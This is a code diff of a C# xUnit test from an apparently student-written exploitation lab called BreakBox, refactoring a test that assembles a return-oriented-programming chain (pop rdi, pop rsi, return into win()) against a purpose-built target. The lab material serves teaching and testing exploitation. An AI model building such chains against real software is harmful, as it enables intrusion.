@@ -1,7 +1,6 @@
 // BreakBox. Written by Max-Anton Horvat. Complex Software Systems (S6).
 // Signature 0x4D414836 = "MAH6" in ASCII (my initials + semester 6). I wrote this.
 
-using System.Linq;
 using Xunit;
 using BreakBox.Forge;
 
@@ -44,7 +43,7 @@ public class NxRopIntegrationTests
         Assert.Equal(2, t.WinArgs.Count);
 
         // pop rdi -> magic1 ; pop rsi -> magic2 ; return into win().
-        var chain = Concat(
+        var chain = Pwn.Concat(
             Pwn.P64(t.GadgetAddresses[0]), Pwn.P64(t.WinArgs[0]),
             Pwn.P64(t.GadgetAddresses[1]), Pwn.P64(t.WinArgs[1]),
             Pwn.P64(t.WinAddress));
@@ -53,6 +52,4 @@ public class NxRopIntegrationTests
 
         Assert.True(won, "the leak-and-ROP exploit should load the magics and reach win()");
     }
-
-    private static byte[] Concat(params byte[][] parts) => parts.SelectMany(p => p).ToArray();
 }
